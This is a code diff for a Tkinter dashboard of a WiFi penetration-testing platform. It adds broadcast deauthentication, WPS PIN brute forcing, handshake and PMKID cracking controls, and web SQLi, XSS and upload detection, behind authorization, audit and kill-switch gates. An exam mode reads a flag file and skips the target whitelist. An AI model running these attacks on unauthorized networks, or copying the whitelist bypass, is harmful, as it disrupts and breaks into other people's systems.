@@ -1,4 +1,4 @@
-"""Tkinter dashboard v0.4 — counselor style + career-platform merge core (stdlib only).
+"""platform-complete-v1 Tkinter dashboard v0.4 — counselor style + career-platform merge core (stdlib only).
 
 v0.4 merge (user 2026-11-20 20:01: combine the two works, merge
 core first so it can prepare for the 小考; other functions proceed
@@ -33,6 +33,8 @@ from __future__ import annotations
 import atexit
 import glob
 import os
+import re
+import tempfile
 import queue
 import shutil
 import signal
@@ -47,16 +49,20 @@ from .audit import AuditWriteError, AuditWriter
 from .killswitch import KillSwitch
 from .tools import ptes_stage_name
 from .chains import (ChainRunner, ParallelRunner, WORDLIST,
-                     deauth_command,
-                     deauth_station_command, handshake_capture_command,
+                     deauth_commands,
+                     handshake_capture_command,
                      hashcat_command, hashcat_show_command,
                      hcxpcapngtool_convert_command,
                      parse_airodump_csv,
                      parse_hashcat_line, parse_reaver_line,
                      pmkid_capture_command, pmkid_convert_command,
-                     pmkid_tools_present, redact_reaver_line,
+                     pmkid_tools_present, redact_line, redact_reaver_line,
+                     resolve_deauth_backend,
                      sort_aps, sort_devices, validate_handshake_file,
                      validate_wps_pin, wps_command, wps_pin_command,
+                     DEFAULT_WPS_PINS, wps_brute_command,
+                     injection_test_command, parse_injection_output,
+                     write_deauth_clients_file,
                      airodump_command, airodump_hop_command)
 from .scope import Scope
 from .state import TaskStore
@@ -129,11 +135,14 @@ def _remove_stale_file(path: str) -> None:
     Only files the chain itself regenerates (.hc22000, .pcapng)
     are removed here; captures (.cap) are evidence and stay.
     """
+    # platform-complete-v1: report failure; caller must warn,
+    # a stale file that cannot be deleted must never pass silently.
     try:
         if os.path.exists(path):
             os.remove(path)
+        return not os.path.exists(path)
     except OSError:
-        pass
+        return False
 
 
 def newest_cap(prefix: str) -> str | None:
@@ -167,7 +176,8 @@ def _put_log_bounded(q: queue.Queue, line: str) -> None:
     """
     if q.qsize() > UI_QUEUE_LOG_MAX:
         return
-    q.put(("log", line))
+    # platform-complete-v1: every log line redacted at the queue.
+    q.put(("log", redact_line(line)))
 
 
 def _reap_scan_proc(proc: subprocess.Popen | None) -> None:
@@ -228,8 +238,12 @@ def scan_prefix(now: float | None = None) -> str:
     prefix it silently writes -02.csv, -03.csv, ... while a reader
     hard-coded to -01.csv stays on stale data. A timestamped prefix
     makes every scan run own a fresh -01.csv.
+    v0.4.17: millisecond resolution — the old second-resolution
+    stamp let two threads started inside the same second share one
+    prefix (and corrupt one CSV); the _scan_starting flag now
+    blocks the double start, and the ms stamp is defence in depth.
     """
-    return f"/tmp/vizcrack-scan-{int(now if now is not None else time.time())}"
+    return f"/tmp/vizcrack-scan-{int((now if now is not None else time.time()) * 1000)}"
 
 
 def _reap_stale_scan_procs() -> list[int]:
@@ -290,6 +304,98 @@ def _reap_stale_scan_procs() -> list[int]:
     return reaped
 
 
+def _reap_own_scan_procs() -> tuple[list[int], list[int]]:
+    """Sweep every platform scan airodump this process owns (v0.4.18).
+
+    Root cause of the 2026-12-02 orphans (PIDs 640640/640647, then
+    655647/655654, still running after the platform was closed):
+    _stop_all / _on_close / _emergency_reap only reaped the ONE proc
+    stored in self._scan_proc. The pre-fix double-start race had
+    spawned TWO airodumps and only the second was stored, so the
+    first was never reaped — and a close during the spawn window
+    has the same shape. Killing the current proc is clearing one
+    run; the fix is a sweep: every airodump-ng whose command line
+    carries the platform's own scan prefix ('vizcrack-scan') AND
+    whose parent is this process (ppid == os.getpid()) or already
+    dead (ppid == 1) is terminated as a process GROUP (the scan
+    runs with start_new_session=True, and via pkexec the real
+    airodump is a grandchild — killing only the pid orphans it).
+    A hand-run airodump (no vizcrack-scan prefix) and another
+    platform instance's live scan (ppid is that platform's pid)
+    are never touched. Returns (reaped, survivors): survivors are
+    reported loudly by the caller, never swallowed silently.
+    """
+    reaped: list[int] = []
+    survivors: list[int] = []
+    try:
+        out = subprocess.run(["ps", "-eo", "pid,ppid,args"],
+                             capture_output=True, text=True,
+                             timeout=10).stdout
+    except (OSError, subprocess.TimeoutExpired):
+        return reaped, survivors
+    me = os.getpid()
+    targets = []
+    for line in out.splitlines():
+        parts = line.split(None, 2)
+        if len(parts) < 3:
+            continue
+        try:
+            pid, ppid = int(parts[0]), int(parts[1])
+        except ValueError:
+            continue
+        args = parts[2]
+        if ("airodump-ng" in args and "vizcrack-scan" in args
+                and ppid in (1, me) and pid != me):
+            targets.append(pid)
+    def _term(pid: int, sig: int) -> None:
+        # Never killpg our OWN process group: a matched pid that
+        # shares it (e.g. a shell one-liner that launched a scan)
+        # would take the platform down with it. Single-pid kill
+        # only in that case; group kill otherwise (the scan runs
+        # with start_new_session=True, and via pkexec the real
+        # airodump is a grandchild — killing only the pid orphans it).
+        try:
+            if os.getpgid(pid) == os.getpgid(0):
+                os.kill(pid, sig)
+            else:
+                os.killpg(os.getpgid(pid), sig)
+        except OSError:
+            try:
+                os.kill(pid, sig)
+            except OSError:
+                pass
+
+    def _wait_deadline(seconds: float) -> list[int]:
+        deadline = time.time() + seconds
+        alive = list(targets)
+        while alive and time.time() < deadline:
+            alive = [p for p in alive if _pid_alive(p)]
+            if alive:
+                time.sleep(0.1)
+        return alive
+
+    for pid in targets:
+        _term(pid, signal.SIGTERM)
+    alive = _wait_deadline(2.0)
+    for pid in alive:
+        _term(pid, signal.SIGKILL)
+    _wait_deadline(2.0)
+    for pid in targets:
+        # A killed child of ours sits as a zombie until reaped, and
+        # kill(pid, 0) still reports a zombie alive — so try to reap
+        # it (best effort; non-children raise ChildProcessError and
+        # are simply not ours to wait for) before classifying.
+        try:
+            os.waitpid(pid, os.WNOHANG)
+        except (ChildProcessError, OSError):
+            pass
+        if _pid_alive(pid):
+            survivors.append(pid)
+        else:
+            reaped.append(pid)
+    return reaped, survivors
+
+
 def _pid_alive(pid: int) -> bool:
     try:
         os.kill(pid, 0)
@@ -327,7 +433,19 @@ def _install_close_handlers(dash: "Dashboard") -> None:
         except Exception:
             pass
         try:
+            # v0.4.18: the tracked proc alone is not enough — sweep
+            # any untracked own scan airodump too (double-start
+            # leftovers, spawn-window leaks). No Tk here, just reap.
+            _reap_own_scan_procs()
+        except Exception:
+            pass
+        try:
             dash.parallel.stop_all()
+        except Exception:
+            pass
+        try:
+            # platform-complete-v1: atexit also hands card back.
+            dash.restore_card(reason="进程退出")
         except Exception:
             pass
 
@@ -341,6 +459,48 @@ def _fmt_elapsed(seconds: float | None) -> str:
     return f"{s // 60:02d}:{s % 60:02d}"
 
 
+def _outcome(status: str, note: str, kind: str = "", **kw) -> dict:
+    """platform-complete-v1: structured step outcome.
+
+    kind drives auto-chain flow (cracked / hash_exhausted /
+    wps_locked / cancelled / failed); note text never does.
+    """
+    out = {"status": status, "note": note, "kind": kind or
+           ("cracked" if status == "已破解" else "failed")}
+    out.update(kw)
+    return out
+
+
+class _OutcomeQueue:
+    """platform-complete-v1: auto-chain queue wrapper.
+
+    Intermediate task_done items are recorded as structured
+    outcomes instead of closing the task; log/progress/psk/field
+    items pass through. qsize delegated for _put_log_bounded.
+    """
+
+    def __init__(self, q):
+        self._q = q
+        self.outcome = None
+
+    def put(self, item):
+        if item and item[0] == "task_done":
+            payload = item[1]
+            if isinstance(payload, dict):
+                self.outcome = payload
+            else:
+                tid, status, note = payload
+                self.outcome = _outcome(status, note, tid=tid)
+            return
+        self._q.put(item)
+
+    def qsize(self):
+        return self._q.qsize()
+
+    def __getattr__(self, name):
+        return getattr(self._q, name)
+
+
 class Dashboard:
     def __init__(self, root: tk.Tk, scope: Scope, store: TaskStore,
                  demo: bool = False):
@@ -349,6 +509,14 @@ class Dashboard:
         self.store = store
         self.demo = demo
         self.parallel = ParallelRunner()
+        # platform-complete-v1: cancel/restore/idempotency state
+        self._cancel_events: dict[int, threading.Event] = {}
+        self._done_reported: set[int] = set()
+        self._progress_last: dict[int, float] = {}
+        self._scan_generation = 0
+        self._card_released = False
+        self._restore_lock = threading.Lock()
+        self._radio_busy = False
         self._ui_queue: queue.Queue = queue.Queue()
         self._log_lines: list[str] = []
         self._log_widget_lines = 0  # lines held by the log Text widget
@@ -358,6 +526,17 @@ class Dashboard:
         self._dev_sort = ("signal", False)
         self._scan_proc: subprocess.Popen | None = None
         self._scan_stop = threading.Event()
+        # v0.4.17: _scan_starting closes the double-start race — the
+        # guard in _start_live_scan used to read only _scan_proc,
+        # which the scan thread sets inside _start_scan_proc, so a
+        # second click inside that window started a second thread
+        # and a second airodump on the SAME second-resolution prefix
+        # (Kali 2026-12-02: two airodumps, same --write file, CSV
+        # corrupted, AP list empty / rows dropped). The flag is set
+        # synchronously on the main thread before the scan thread
+        # starts, and cleared once the thread has set _scan_proc
+        # (or failed), and on stop/close.
+        self._scan_starting = False
         self._close_requested = threading.Event()
         self._nic_labels: dict[str, tk.Label] = {}
         self._cracked_psk: dict[int, str] = {}
@@ -367,6 +546,10 @@ class Dashboard:
         # yields nothing new.
         (self._attack_iface, self._monitor_iface,
          self._iface_reason) = nic.auto_select_interfaces()
+        # deauth 后端（Airgorah 式选择，2026-12-02）：aireplay-ng
+        # 默认；mdk4 更激进，缺失自动回落 aireplay-ng；auto 自动
+        # 选在场的。面板下拉框改这里，握手链与手动 deauth 共用。
+        self._deauth_backend_var = tk.StringVar(value="aireplay-ng")
         # v0.4 merge core: audit writer + Kill Switch lock (persistent).
         # Audit init failure is fail-closed: no active actions until
         # the audit log can be written.
@@ -390,13 +573,17 @@ class Dashboard:
         self._load_demo_or_empty()
         # Startup authorization gate, written to the audit log.
         if self.scope.authorization_ok():
-            self._audit_event("放行", action="启动时授权校验",
-                              authorization_id=self.scope.auth_id,
-                              authorization_sha256=self.scope.auth_sha256,
-                              result="授权有效")
+            if not self._audit_event("放行", action="启动时授权校验",
+                                  authorization_id=self.scope.auth_id,
+                                  authorization_sha256=self.scope.auth_sha256,
+                                  result="授权有效"):
+                self.log("启动授权审计写入失败，主动动作停用。")
+                self._audit_failed = True
         else:
-            self._audit_event("拒绝", action="启动时授权校验",
-                              result=f"拒绝：{self.scope.auth_reason}")
+            if not self._audit_event(
+                    "拒绝", action="启动时授权校验",
+                    result=f"拒绝：{self.scope.auth_reason}"):
+                self.log("启动拒绝审计写入失败。")
             self.log(f"授权校验未通过：{self.scope.auth_reason}。主动动作已停用，"
                      "先重新授权（见 README：write_authorization）。")
         self._tick()
@@ -405,6 +592,39 @@ class Dashboard:
         if stale:
             self.log(f"已清理上次残留的扫描进程：{', '.join(map(str, stale))}"
                      "（上次关闭时没杀掉，见 v0.4.7 说明）。")
+        # platform-polish-v1: sub-thread crashes go to the GUI log,
+        # not only the terminal (deauth thread died silently in
+        # the UI on 2026-12-13).
+        def _thread_excepthook(args):
+            self._ui_queue.put(("log",
+                f"子线程异常 {args.thread.name}：{args.exc_value!r}"))
+        threading.excepthook = _thread_excepthook
+        # platform-polish-v1: tasks left 攻击中 by a previous run
+        # are closed honestly instead of hanging forever.
+        if not self.demo:
+            for t in self.store.attacking_tasks():
+                try:
+                    self.store.transition(
+                        t["id"], "失败", note="平台重启，任务中断",
+                        fail_reason="平台重启中断",
+                        next_step="确认网卡状态后重新开始")
+                    self.log(f"任务 #{t['id']} 上次未完成，已标记失败"
+                             "（平台重启中断，已入验证队列）。")
+                except ValueError as exc:
+                    self.log(f"任务 #{t['id']} 重启对账失败：{exc}")
+            # platform-complete-v1: startup reconciliation — hand
+            # card back, restore physical monitor, clear old scan tmp.
+            self.restore_card(reason="启动对账")
+            removed = 0
+            for path in glob.glob("/tmp/vizcrack-scan-*"):
+                try:
+                    os.remove(path); removed += 1
+                except OSError:
+                    pass
+            if removed:
+                self.log(f"启动对账：清理旧扫描临时文件 {removed} 个。")
+            ready, reason = nic.wlan1mon_ready(self._monitor_iface)
+            self.log(f"启动对账：监听口 {'就绪' if ready else '未就绪'}（{reason}）。")
 
     # -- audit helpers (v0.4, fail-closed) -----------------------------------
     def _audit_event(self, event_type: str, **kwargs) -> bool:
@@ -445,6 +665,31 @@ class Dashboard:
         if not self.scope.authorization_ok():
             return False, f"授权校验未通过：{self.scope.auth_reason}"
         return True, "放行"
+
+    def _exam_mode(self) -> bool:
+        """考试模式是否开启：读职业平台的旗标文件
+        platform-data/exam_mode.json（mode == "exam"）。
+        读不到 / 读坏 / 不是 exam 都当职业模式（fail-closed，
+        白名单检查照常）。考试模式下白名单检查跳过——考试目标
+        是现场发现的，不可能事先写进白名单；留下的边界是 Kill
+        Switch、授权、审计与锁定快照。2026-12-02 用户报考试
+        模式下新发现目标仍被白名单拦住（即点即用做不到）。"""
+        import json
+        candidates: list[str] = []
+        env = os.environ.get("AITOOLS_EXAM_MODE_FILE")
+        if env:
+            candidates.append(env)
+        candidates.append(os.path.join(
+            self._base_dir, "..", "platform-data", "exam_mode.json"))
+        candidates.append("/media/data/aitools/platform-data/exam_mode.json")
+        for path in candidates:
+            try:
+                with open(path, encoding="utf-8") as fh:
+                    data = json.load(fh)
+                return isinstance(data, dict) and data.get("mode") == "exam"
+            except (OSError, ValueError):
+                continue
+        return False
 
     # -- layout ------------------------------------------------------------
     def _style(self) -> None:
@@ -647,6 +892,8 @@ class Dashboard:
                                        exportselection=False)
         self.dash_ap_list.pack(fill="both", expand=True, padx=6, pady=2)
         self.dash_ap_list.bind("<<ListboxSelect>>", self._on_dash_ap_select)
+        self.dash_ap_list.bind("<Control-c>", self._copy_selected_ap)
+        self.dash_ap_list.bind("<Button-3>", self._copy_selected_ap)
         tk.Label(left, text="范围白名单", bg=CARD, fg=MUTED,
                  font=("Monospace", 10, "bold")).pack(anchor="w", padx=6, pady=(6, 0))
         scope_txt = "\n".join(
@@ -740,6 +987,14 @@ class Dashboard:
         wifi.pack(fill="both", expand=True)
         left = tk.Frame(wifi, bg=BG)
         left.pack(side="left", fill="both", expand=False)
+        self._wifi_left = left
+        # v0.4.18: 只显示 WiFi 开关 — 隐藏设备列表，只看 AP；扫描仍在
+        # 后台收集设备（deauth 要用），只是不显示。
+        self._wifi_only_var = tk.BooleanVar(value=False)
+        tk.Checkbutton(left, text="只显示 WiFi（隐藏设备）",
+                       variable=self._wifi_only_var,
+                       bg=BG, fg=FG, selectcolor=CARD, activebackground=BG,
+                       command=self._toggle_wifi_only).pack(anchor="w")
         tk.Label(left, text="AP 列表（点选）", bg=BG, fg=FG,
                  font=("Monospace", 10, "bold")).pack(anchor="w")
         self.ap_list = tk.Listbox(left, bg=CARD, fg=FG, width=34,
@@ -749,8 +1004,11 @@ class Dashboard:
                                   exportselection=False)
         self.ap_list.pack(fill="both", expand=True)
         self.ap_list.bind("<<ListboxSelect>>", self._on_ap_select)
+        self.ap_list.bind("<Control-c>", self._copy_selected_ap)
+        self.ap_list.bind("<Button-3>", self._copy_selected_ap)
         right = tk.Frame(wifi, bg=BG)
         right.pack(side="left", fill="both", expand=True, padx=(6, 0))
+        self._wifi_right = right
         tk.Label(right, text="连接设备列表（默认可见，无需再点）",
                  bg=BG, fg=FG, font=("Monospace", 10, "bold")).pack(anchor="w")
         dev_frame = tk.Frame(right, bg=BG)
@@ -779,6 +1037,8 @@ class Dashboard:
         # Attack buttons: selected AP + human confirm before queueing.
         atk = tk.Frame(parent, bg=BG)
         atk.pack(fill="x", pady=2)
+        tk.Button(atk, text="开始 自动链", bg=CARD, fg=FG,
+                  command=lambda: self._start_attack("auto")).pack(side="left", padx=2)
         tk.Button(atk, text="开始 WPS", bg=CARD, fg=FG,
                   command=lambda: self._start_attack("wps")).pack(side="left", padx=2)
         tk.Button(atk, text="开始 WPS -p", bg=CARD, fg=FG,
@@ -791,6 +1051,17 @@ class Dashboard:
                   command=lambda: self._start_attack("pmkid")).pack(side="left", padx=2)
         tk.Button(atk, text="对选中设备 deauth", bg=CARD, fg=FG,
                   command=self._deauth_selected_station).pack(side="left", padx=2)
+        tk.Button(atk, text="全部设备 deauth（广播）", bg=CARD, fg=FG,
+                  command=self._deauth_broadcast).pack(side="left", padx=2)
+        tk.Label(atk, text="deauth 后端", bg=BG, fg=MUTED).pack(
+            side="left", padx=(4, 0))
+        # ttk.Combobox（不用 tk.OptionMenu）：OptionMenu 是经典 tk
+        # Menubutton，默认浅色，在深色界面上看着像反灰，嵌入职业
+        # 平台时用户报点按无反应（2026-12-02）。Combobox 与职业
+        # 平台 AI 自主面板同款，readonly 可点，值仍进同一个变量。
+        ttk.Combobox(atk, textvariable=self._deauth_backend_var,
+                     values=["aireplay-ng", "mdk4", "auto"],
+                     width=12, state="readonly").pack(side="left")
         tk.Button(atk, text="开始实时扫描", bg=CARD, fg=FG,
                   command=self._start_live_scan).pack(side="left", padx=2)
         tk.Button(atk, text="重建监听口", bg=CARD, fg=FG,
@@ -968,11 +1239,17 @@ class Dashboard:
 
     # -- defense view: RESERVED placeholder only (v0.4) ----------------------
     def _build_defense_view(self, parent: tk.Frame) -> None:
-        tk.Label(parent, text="防守（预留，待日后增补）", bg=BG, fg=FG,
+        tk.Label(parent, text="防守", bg=BG, fg=FG,
                  font=("Monospace", 11, "bold")).pack(anchor="w", pady=4)
-        tk.Label(parent, text="防守自动拦截 / 锁定 / 追踪在职业平台也只有设计稿，未建成；"
-                              "这里只留位置，不实现、不自动处置。",
+        tk.Label(parent, text="本机防御自检（只读，不改系统）：SSH、对外监听、"
+                              "防火墙、Kill Switch、审计。结果写审计日志。",
                  bg=BG, fg=MUTED, font=("Monospace", 10)).pack(anchor="w")
+        tk.Button(parent, text="运行防御自检", bg=CARD, fg=FG,
+                  command=self._refresh_defense).pack(anchor="w", pady=4)
+        self._defense_lbl = tk.Label(parent, text="尚未运行自检", bg=BG,
+                                     fg=FG, font=("Monospace", 10),
+                                     justify="left", anchor="w")
+        self._defense_lbl.pack(anchor="w", pady=4)
         for name, note in (
                 ("监控（预留）", "监控 → 发现：扫描 / 弱口令尝试告警，留位。"),
                 ("告警（预留）", "告警分流：误报不直接触发处置，留位。"),
@@ -1016,29 +1293,236 @@ class Dashboard:
                  "发现汇总 / 逐条发现 / 攻击链 / 修复路线图 / 复测 / 附录），见导出文件 report.html。"
                  "未验证的发现不进报告正文，只进待验证清单。")
 
-    # -- Web view: reserved items only, no implementation ---------------------
+    # -- Web view: wired to the three top-level Web modules --------------
+    # web-wiring-v1
+    # SQL注入 / XSS / 文件上传，接线在 2026-12-05：只改 Web 页，
+    # 不动 WiFi 结构。三个模块在职业平台顶层（web_sqli.py /
+    # web_xss.py / web_upload.py），各返回 {vulnerable, evidence,
+    # method, reason}，各有 lock_target(url, param) 不可变快照。
+    # 本文件不读、不复制、不运行这三个模块的源码，只按接口调用；
+    # 导入失败时显示“模块未安装”，不让 GUI 崩掉。
+    WEB_MODULES = (
+        # (显示名, 模块名, 类名, 检测方法名, 默认参数名, 说明)
+        ("SQL注入", "web_sqli", "WebSqli", "sqli_scan", "id",
+         "报错型 + 布尔型检测，不取数据、不写、不删"),
+        ("XSS", "web_xss", "WebXss", "xss_scan", "q",
+         "反射型检测，无害标记，不 POST、不测存储型"),
+        ("文件上传", "web_upload", "WebUpload", "file_upload_scan", "file",
+         "只传一次无害 .txt，不传可执行文件、不执行上传文件"),
+    )
+
     def _build_web_view(self, parent: tk.Frame) -> None:
-        from web.stub import WEB_RESERVED_ITEMS
-        tk.Label(parent, text="Web 功能（预留，待日后增补）", bg=BG, fg=FG,
+        tk.Label(parent, text="Web 安全检测（只打约定目标）", bg=BG, fg=FG,
                  font=("Monospace", 11, "bold")).pack(anchor="w", pady=4)
-        tk.Label(parent, text="这三项只留位置，不实现、不启动任何子进程；"
-                              "补进时不改 WiFi 结构，同样只打约定目标。",
-                 bg=BG, fg=MUTED, font=("Monospace", 10)).pack(anchor="w")
-        for item in WEB_RESERVED_ITEMS:
+        tk.Label(parent, text="先锁定目标，再点检测；只做检测，不取数据、"
+                              "不写、不删、不执行上传文件。未锁定不检测，"
+                              "急停锁定 / 授权失效时检测被拒。",
+                 bg=BG, fg=MUTED, font=("Monospace", 10),
+                 wraplength=900, justify="left").pack(anchor="w")
+        self._web_state: dict[str, dict] = {}
+        for name, mod_name, cls_name, scan_name, default_param, desc in \
+                self.WEB_MODULES:
             card = tk.Frame(parent, bg=CARD, highlightbackground=BORDER,
                             highlightthickness=1)
             card.pack(fill="x", pady=4)
-            tk.Label(card, text=f"{item['name']}  ——  预留", bg=CARD, fg=FG,
-                     font=("Monospace", 11, "bold")).pack(side="left", padx=8, pady=6)
-            tk.Label(card, text=f"工具名：{item['tool']}", bg=CARD, fg=MUTED,
-                     font=("Monospace", 10)).pack(side="left", padx=8)
-            tk.Button(card, text="预留，待日后增补", bg=CARD, fg=MUTED,
-                      command=lambda n=item['name']: self._on_web_reserved(n)
-                      ).pack(side="right", padx=8, pady=4)
+            tk.Label(card, text=name, bg=CARD, fg=FG,
+                     font=("Monospace", 11, "bold")).pack(anchor="w",
+                                                          padx=8, pady=(6, 0))
+            tk.Label(card, text=desc, bg=CARD, fg=MUTED,
+                     font=("Monospace", 10)).pack(anchor="w", padx=8)
+            row = tk.Frame(card, bg=CARD)
+            row.pack(fill="x", padx=8, pady=4)
+            tk.Label(row, text="目标 URL", bg=CARD, fg=FG,
+                     font=("Monospace", 10)).pack(side="left")
+            url_ent = tk.Entry(row, width=62, bg=BG, fg=FG,
+                               insertbackground=FG,
+                               font=("Monospace", 10))
+            url_ent.pack(side="left", padx=(4, 12))
+            tk.Label(row, text="参数", bg=CARD, fg=FG,
+                     font=("Monospace", 10)).pack(side="left")
+            param_ent = tk.Entry(row, width=14, bg=BG, fg=FG,
+                                 insertbackground=FG,
+                                 font=("Monospace", 10))
+            param_ent.insert(0, default_param)
+            param_ent.pack(side="left", padx=(4, 12))
+            tk.Button(row, text="锁定", bg=CARD, fg=FG,
+                      command=lambda n=name: self._on_web_lock(n)
+                      ).pack(side="left", padx=4)
+            tk.Button(row, text="检测", bg=CARD, fg=FG,
+                      command=lambda n=name: self._on_web_scan(n)
+                      ).pack(side="left", padx=4)
+            result_lbl = tk.Label(card, text="未锁定", bg=CARD, fg=MUTED,
+                                  font=("Monospace", 10), anchor="w",
+                                  justify="left", wraplength=900)
+            result_lbl.pack(fill="x", padx=8, pady=(0, 6))
+            self._web_state[name] = {
+                "module": mod_name, "class": cls_name, "scan": scan_name,
+                "url_entry": url_ent, "param_entry": param_ent,
+                "result_label": result_lbl, "locked": False,
+                "locked_url": "", "locked_param": "", "instance": None,
+                "busy": False,
+            }
+
+    def _web_load_module(self, mod_name: str, cls_name: str):
+        """Lazy import one Web module; returns (class, error).
+
+        Tries the normal import first, then the platform top level
+        (职业平台根目录，web_*.py 在那里) — searched, not assumed.
+        Never crashes the caller; failure is reported as a string.
+        """
+        import importlib
+        import sys
+        try:
+            mod = importlib.import_module(mod_name)
+            return getattr(mod, cls_name), ""
+        except (ImportError, AttributeError):
+            pass
+        candidates = [
+            os.path.join(self._base_dir, "..", mod_name + ".py"),
+            os.path.join(self._base_dir, mod_name + ".py"),
+            os.path.join("/media/data/aitools", mod_name + ".py"),
+        ]
+        for path in candidates:
+            try:
+                if os.path.isfile(path):
+                    sys_dir = os.path.dirname(os.path.abspath(path))
+                    if sys_dir not in sys.path:
+                        sys.path.insert(0, sys_dir)
+                    mod = importlib.import_module(mod_name)
+                    return getattr(mod, cls_name), ""
+            except (ImportError, AttributeError):
+                continue
+        return None, "模块未安装"
+
+    def _web_set_result(self, name: str, text: str, colour: str = MUTED) -> None:
+        state = self._web_state.get(name)
+        if state is not None:
+            try:
+                state["result_label"].config(text=text, fg=colour)
+            except tk.TclError:
+                pass
+
+    def _on_web_lock(self, name: str) -> None:
+        state = self._web_state.get(name)
+        if state is None:
+            return
+        url = state["url_entry"].get().strip()
+        param = state["param_entry"].get().strip()
+        if not url or not param:
+            self._web_set_result(name, "被拒：先填目标 URL 和参数。", RED)
+            return
+        allowed, reason = self._gate_active_action(f"Web {name} 锁定")
+        if not allowed:
+            self._web_set_result(name, f"被拒：{reason}", RED)
+            self.log(f"Web {name} 锁定被拒。")
+            return
+        cls, err = self._web_load_module(state["module"], state["class"])
+        if cls is None:
+            self._web_set_result(name, f"被拒：{err}。", RED)
+            self.log(f"Web {name} 锁定被拒：模块未安装。")
+            return
+        try:
+            try:
+                inst = cls()
+            except TypeError:
+                inst = cls(self._base_dir)
+        except Exception as exc:
+            self._web_set_result(name, f"被拒：模块无法初始化：{exc}", RED)
+            return
+        try:
+            result = inst.lock_target(url, param)
+        except Exception as exc:
+            self._web_set_result(name, f"被拒：{exc}", RED)
+            self.log(f"Web {name} 锁定被拒。")
+            return
+        if result is False or (isinstance(result, dict)
+                               and not result.get("ok", True)):
+            detail = ""
+            if isinstance(result, dict):
+                detail = str(result.get("reason", ""))[:120]
+            self._web_set_result(name, f"被拒：{detail or '锁定失败'}", RED)
+            self.log(f"Web {name} 锁定被拒。")
+            return
+        state["instance"] = inst
+        state["locked"] = True
+        state["locked_url"] = url
+        state["locked_param"] = param
+        self._web_set_result(name, f"已锁定：{name}，目标与参数已记入快照。",
+                             GREEN)
+        self.log(f"Web {name} 已锁定。")
+
+    def _on_web_scan(self, name: str) -> None:
+        state = self._web_state.get(name)
+        if state is None:
+            return
+        if state["busy"]:
+            return
+        url = state["url_entry"].get().strip()
+        param = state["param_entry"].get().strip()
+        if not state["locked"] or state["instance"] is None:
+            self._web_set_result(name, "被拒：先点锁定，再点检测。", RED)
+            return
+        if url != state["locked_url"] or param != state["locked_param"]:
+            self._web_set_result(
+                name, "被拒：目标或参数改了，先重新锁定该目标。", RED)
+            return
+        allowed, reason = self._gate_active_action(f"Web {name} 检测")
+        if not allowed:
+            self._web_set_result(name, f"被拒：{reason}", RED)
+            self.log(f"Web {name} 检测被拒。")
+            return
+        state["busy"] = True
+        self._web_set_result(name, "检测中…", MUTED)
+        inst = state["instance"]
+        scan_name = state["scan"]
+
+        def _run() -> None:
+            try:
+                result = getattr(inst, scan_name)(url, param)
+            except Exception as exc:
+                result = {"vulnerable": False, "error": True,
+                          "evidence": "", "method": scan_name,
+                          "reason": f"检测异常：{exc}"}
+            # Thread-safe: never touch Tk from the worker thread.
+            # The main thread drains _ui_queue in _tick (every 500 ms),
+            # same pattern as scan / task_done.
+            self._ui_queue.put(("web_result", (name, result)))
+
+        threading.Thread(target=_run, daemon=True).start()
+
+    def _web_show_result(self, name: str, result) -> None:
+        state = self._web_state.get(name)
+        if state is None:
+            return
+        state["busy"] = False
+        if not isinstance(result, dict):
+            self._web_set_result(name, "被拒：模块返回异常。", RED)
+            return
+        evidence = str(result.get("evidence", ""))[:120]
+        reason = str(result.get("reason", ""))[:120]
+        method = str(result.get("method", ""))[:40]
+        if result.get("error"):
+            self._web_set_result(
+                name, f"检测失败：{name} —— {reason}", RED)
+            self.log(f"Web {name} 检测异常：{reason}")
+        elif result.get("vulnerable"):
+            text = f"发现可利用：{name}（方法 {method}）"
+            if reason:
+                text += f"\n{reason}"
+            if evidence:
+                text += f"\n证据：{evidence}"
+            self._web_set_result(name, text, RED)
+            self.log(f"Web {name} 检测：发现可利用（{method}）。")
+        else:
+            text = f"未发现：{name}"
+            if reason:
+                text += f" —— {reason}"
+            self._web_set_result(name, text, GREEN)
+            self.log(f"Web {name} 检测：未发现。")
 
     def _on_web_reserved(self, name: str) -> None:
-        self._alert("Web 预留", f"{name}：预留，待日后增补。\n\n现在不实现、不执行。")
-        self.log(f"Web 预留项被点击：{name}（预留，未执行）。")
+        # Retired with web-wiring-v1: the Web tab is wired now.
+        self.log(f"Web {name}：已接线，请用锁定 / 检测。")
 
     def _on_dash_ap_select(self, _event=None) -> None:
         """Dashboard AP listbox: mirror the selection into the WiFi
@@ -1075,34 +1559,101 @@ class Dashboard:
             self._show_devices(self.aps[0]["bssid"] if self.aps else "")
             self._draw_charts()
 
+    def _toggle_wifi_only(self) -> None:
+        """只显示 WiFi 开关（v0.4.18）：隐藏/恢复设备列表。
+
+        只改显示，不改扫描：扫描仍在后台收集设备（deauth 要用），
+        隐藏时设备树照常更新，只是看不见。勾上时 AP 列表展开占满。
+        """
+        if self._wifi_only_var.get():
+            self._wifi_right.pack_forget()
+            self._wifi_left.pack_configure(expand=True)
+        else:
+            self._wifi_left.pack_configure(expand=False)
+            self._wifi_right.pack(side="left", fill="both",
+                                  expand=True, padx=(6, 0))
+
     def _refresh_ap_list(self) -> None:
-        # Short display form so the list fits in 34 chars; the full
-        # BSSID stays in self._ap_display_order for selection mapping.
-        # v0.4.16 fix (Kali 2026-11-30): the scan refresh used to
-        # delete(0, "end") and re-insert every AP, which wiped the
-        # user's AP selection on every scan update — the user had only
-        # the seconds between two updates to pick an AP and then a
-        # device. Preserve the selected BSSID across the rebuild.
+        # ap-list-stable-v1 (Kali 2026-12-12): the scan refresh used
+        # to delete(0, "end") and re-insert every AP sorted by
+        # signal, so rows jumped on every update — the user could
+        # not copy the list or click a row steadily. Keep the
+        # display order stable (existing APs keep their row, new
+        # APs append at the end, gone APs drop out) and update row
+        # text in place only when it changed. Short display form so
+        # the list fits in 34 chars; the full BSSID stays in
+        # self._ap_display_order for selection mapping and copy.
         sel = self._selected_ap()
         sel_bssid = sel["bssid"] if sel else None
-        self._ap_display_order = sort_aps(self.aps, "signal")
-        self.ap_list.delete(0, "end")
-        self.dash_ap_list.delete(0, "end")
-        restore = None
-        for idx, ap in enumerate(self._ap_display_order):
-            text = (f"{ap['ssid']} …{ap['bssid'][-8:]} "
-                    f"CH{ap['channel']} {ap['power']}dBm")
-            self.ap_list.insert("end", text)
-            self.dash_ap_list.insert("end", text)
-            if sel_bssid and ap["bssid"] == sel_bssid:
-                restore = idx
-        if restore is not None:
-            self._syncing_ap_selection = True
-            try:
-                self.ap_list.selection_set(restore)
-                self.dash_ap_list.selection_set(restore)
-            finally:
-                self._syncing_ap_selection = False
+        fresh = {ap["bssid"]: ap for ap in self.aps}
